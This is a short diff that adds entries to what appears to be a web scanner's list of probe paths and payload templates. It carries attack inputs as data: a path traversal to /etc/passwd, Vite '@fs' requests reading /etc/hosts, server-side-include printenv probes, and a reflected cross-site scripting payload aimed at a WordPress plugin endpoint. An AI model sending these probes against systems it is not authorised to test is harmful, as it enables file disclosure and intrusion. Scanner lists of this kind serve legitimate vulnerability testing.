@@ -239,3 +239,14 @@
 /{{proxy}}/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
 /index.php?title=Special:Ask&q=%5B%5BText%3A%3A{{url_encode(payload)}}%5D%5D&debug=1
 /w/index.php?title=Special:Ask&q=%5B%5BText%3A%3A{{url_encode(payload)}}%5D%5D&debug=1
+/printenv.shtml?{{url_encode(payload)}}
+/ssi/printenv.shtml?{{url_encode(payload)}}
+/?action=shield_action&ex=display_full_page_dynamic&render_slug=render_shield_wploginreplica_header&title=nuclei&message=%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E
+/@vite/client
+/@fs/etc/hosts
+/@fs/etc/hosts?worker&import
+/public/model_hub/info
+/public/mcp_hub
+/api/v1/tenants/current
+/api/v1/consolidated-api/view
+/api/v1/users/features
